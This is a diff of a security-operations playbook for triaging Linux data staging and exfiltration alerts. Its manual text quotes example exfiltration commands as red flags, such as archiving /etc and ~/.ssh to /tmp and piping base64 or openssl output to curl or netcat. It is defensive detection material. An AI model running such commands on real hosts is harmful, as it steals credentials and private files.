@@ -1,93 +1,54 @@
 id: omega-playbook-lnx-data-staging-and-exfiltration
 title: Data staged or sent out of the host
-summary: >-
-  Sensitive directories archived into /tmp, a local file uploaded with curl or wget, base64-encoded data sent with curl, wget, netcat or openssl in one command, or a file copied to cloud storage with a command line client (aws s3 cp/sync, azcopy, gsutil, az storage blob). Decide whether the data leaving is a backup or deployment, or theft.
+summary: Sensitive paths archived to /tmp, files uploaded with curl or nc, or copied to cloud storage; decide if it is a backup or theft.
 mitre_attack: [T1560.001, T1074.001, T1048, T1041, T1567.002, T1132.001]
 inputs:
   host.name: {description: 'host the data left from', required: true}
   user.name: {description: 'account that ran the command', required: true}
-  process.name: {description: 'tool used (tar, zip, curl, wget, nc, openssl, aws, azcopy, gsutil...)', required: true}
-  process.command_line: {description: 'command line with the file, destination and options', required: true}
-  process.parent.name: {description: 'parent process (cloud upload and encoded-data rules)', required: false}
+  process.name: {description: 'tool used (tar, zip, curl, nc, openssl, aws, azcopy...)', required: true}
+  destination.ip: {description: 'destination address if known; else the command line', required: false}
 steps:
 - id: read-command
   phase: qualify
   title: Read what was gathered and where it went
-  manual: |
-    Read the command as data. Staging: `tar czf /tmp/x.tgz /etc /root/.ssh /home /var/www`, `zip -r /dev/shm/.a /var/lib/mysql`. Upload: `curl -T file https://x`, `curl -F file=@/etc/passwd`, `curl -d @dump.sql`, `wget --post-file=`. Encoded: `base64 file | curl -d @- http://x`,
-    `cat file | openssl enc | nc host port`. Cloud: `aws s3 cp /var/backups s3://bucket/`, `azcopy copy`, `gsutil cp`. Note the data (what the path holds), the destination (your own bucket and domain, or a public address, a paste or file-sharing site), and the options.
-    A backup job uploads the same path to the same destination on a schedule; staging in /tmp of `/etc`, `~/.ssh`, `/home` or a database directory by an interactive user is the exfiltration prelude.
+  manual: "Red flags: `tar czf /tmp/x /etc /root/.ssh /home`, `curl -T`, `curl -d @file`, `base64 file | curl -d @-`, `aws s3 cp`. Note the data, the destination (your own bucket or a public address) and the options."
   tool: search_logs
-  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:process AND event.type:start', from: alert-30m, to: alert+1h, size: 100, fields: ['@timestamp', 'process.name', 'process.command_line', 'process.parent.name']}
-  decide: >-
-    Sensitive paths to a temporary directory, a public or unknown destination, or encoded content sent in one command goes on. A scheduled backup or build artifact to your own storage by its own account goes to the close conditions.
+  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:process AND event.type:start', from: alert-30m, to: alert+1h, size: 50, fields: ['@timestamp', 'process.command_line', 'process.parent.name']}
+  decide: Sensitive paths in /tmp, an unknown destination or encoded content goes on; a scheduled backup is a close.
 - id: schedule-check
   phase: qualify
-  title: Check whether it repeats on a schedule
-  manual: >-
-    Count how often the same tool and user ran on this host over 30 days. A daily or hourly rhythm at the same minute is a job; a single new occurrence is not. Compare with `crontab -l -u {{user.name}}` and `systemctl list-timers`.
+  title: Does it repeat on a schedule?
+  manual: "Count the same tool and user over 30 days. A daily rhythm with a cron or backup-agent parent is a job; a first occurrence is not."
   tool: aggregate_logs
   args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:process AND event.type:start AND process.name:"{{process.name}}"', from: now-30d, to: now, interval: 1d, group_by: process.parent.name, group_size: 10}
-  decide: >-
-    A steady rhythm with a cron or backup-agent parent is routine; first occurrence goes on.
 - id: destination
   phase: scope
-  title: Identify the destination
-  manual: >-
-    Take the host, domain or bucket from the command line and check it: registration age and owner (RDAP), reputation, whether it is a storage account of your company (`aws s3 ls` with an authorised identity, the cloud console) or a third party. A bucket outside your organisation, a file-sharing or paste site (transfer.sh, pastebin, webhook.site), or a bare public address is an exfiltration channel.
+  title: Identify the destination and the volume
+  manual: "Check the host, domain or bucket from the command line (RDAP, reputation, is it your tenant?). Paste or file-sharing sites are exfil channels. Size: `ls -l`, `tar tzf`, firewall bytes."
   tool: search_logs
-  args: {query: 'host.name:"{{host.name}}" AND event.category:network AND event.action:connection_attempted AND process.name:"{{process.name}}"', from: alert-5m, to: alert+1h, size: 30, fields: ['@timestamp', 'destination.ip', 'destination.port', 'process.name']}
-- id: volume
-  phase: scope
-  title: Measure how much left
-  manual: >-
-    Check the size of the archive (`ls -l`, `du -sh`) and, on the firewall or flow logs, the bytes sent by {{host.name}} to the destination in the last day. A few kilobytes is a config; gigabytes is a database or a home directory. List the files in the archive (`tar tzf`) to know exactly what was taken, and classify it (secrets, personal data, source code).
+  args: {query: 'host.name:"{{host.name}}" AND event.category:network AND event.action:connection_attempted AND process.name:"{{process.name}}"', from: alert-5m, to: alert+1h, size: 20, fields: ['@timestamp', 'destination.ip', 'destination.port']}
 - id: actor-login
   phase: scope
-  title: See who ran it and from where
-  manual: >-
-    Read the logins of {{user.name}} on {{host.name}} (`last -i`, `/var/log/auth.log`). A new address or a service account with a shell means the data was taken by an intruder, not by the account owner.
+  title: Who ran it and from where?
+  manual: "Read the logins of {{user.name}} (`last -i`). A new address or a service account with a shell means an intruder took the data."
   tool: search_logs
-  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:authentication', from: alert-6h, to: alert+30m, size: 30, fields: ['@timestamp', 'event.action', 'event.outcome', 'source.ip', 'system.auth.ssh.method']}
-- id: prior-alerts
-  phase: scope
-  title: Look at the other alerts of the host
-  manual: >-
-    Check the earlier alerts for {{host.name}} (all rules, 7 days). Staging after credential reads, discovery, a shell or an escalation is the collection stage of an intrusion.
-  tool: alert_history
-  args: {entity: '{{host.name}}', all_rules: true, days: 7}
-- id: collect-evidence
-  phase: contain
-  title: Collect a triage package and keep the archive
-  manual: >-
-    Keep the staged archive (`cp -p`, `sha256sum`, `tar tzf` listing) and the command history. Take the EDR triage package before cleaning /tmp.
-  action: collect_triage_package
-  args: {host: '{{host.name}}'}
+  args: {query: 'host.name:"{{host.name}}" AND user.name:"{{user.name}}" AND event.category:authentication', from: alert-6h, to: alert+30m, size: 30, fields: ['@timestamp', 'event.outcome', 'source.ip']}
 - id: block-destination
   phase: contain
   title: Block the destination
-  manual: >-
-    Block the destination (domain on the proxy or resolver; address on the firewall, direction out) for the whole network, for 30 days. For a cloud bucket, add a deny in the egress proxy and, if it is your tenant, revoke the key that wrote to it.
-  decide: >-
-    The destination is in the command line, not in the alert fields; once you have the domain or address, run the block_domain or block_ip action with it.
+  manual: "Keep the archive (`sha256sum`, `tar tzf`) first. The destination is in the command line: block the domain on the proxy or the address on the firewall for 30 days."
+  action: block_ip
+  args: {ip: '{{destination.ip}}', duration: 30d, direction: out}
 - id: disable-account
   phase: contain
-  title: Lock the account if it is not the owner
-  manual: >-
-    If the actor is not the account owner, lock the account (`usermod -L {{user.name}}`, `pkill -KILL -u {{user.name}}`), and rotate the secrets that were in the archive.
+  title: Lock the account if not the owner
+  manual: "If the actor is not the owner: `usermod -L {{user.name}}`, `pkill -KILL -u {{user.name}}`, rotate the secrets in the archive. Personal data out: tell the DPO (72 h under GDPR)."
   action: disable_account
   args: {user: '{{user.name}}'}
-- id: close-case
-  phase: close
-  title: Record the case and the data classification
-  manual: >-
-    Record the files, their classification (personal data, secrets, code), the destination and the size. If personal data left the company, pass the case to the data-protection officer within the legal notification delay (72 hours under GDPR).
-  action: create_ticket
-  args: {title: 'Data staged or exfiltrated from {{host.name}}', severity: high, body: 'Files, classification, destination, size, actor, actions.'}
 escalate_if:
-- 'Sensitive data (secrets, SSH keys, personal data, source code, database files) was archived or sent to a destination outside your organisation.'
-- 'The command ran in a session that is not the owner''s, or the destination is a paste, file-sharing or unregistered-looking domain or a bare IP.'
-- 'The volume is large (hundreds of megabytes or more), or credential, shell or escalation alerts exist on the host.'
+- Sensitive data (secrets, keys, personal data, code, database files) was archived or sent outside your organisation.
+- The session is not the owner's, or the destination is a paste or file-sharing site or a bare IP.
+- The volume is large (hundreds of MB), or credential, shell or escalation alerts exist on the host.
 close_if:
-- {when: 'A scheduled backup, log shipping or deployment job of the same user, parent and destination as in the previous 30 days uploads its own data to your own storage', verdict: false_positive}
-- {when: 'The upload is a documented transfer to a partner or a vendor support case, the destination and data are approved by the data owner', verdict: benign_true_positive}
+- {when: "Scheduled backup or deployment job with the same user, parent and destination as the last 30 days", verdict: false_positive}
+- {when: "Documented transfer to a partner or vendor, approved by the data owner", verdict: benign_true_positive}
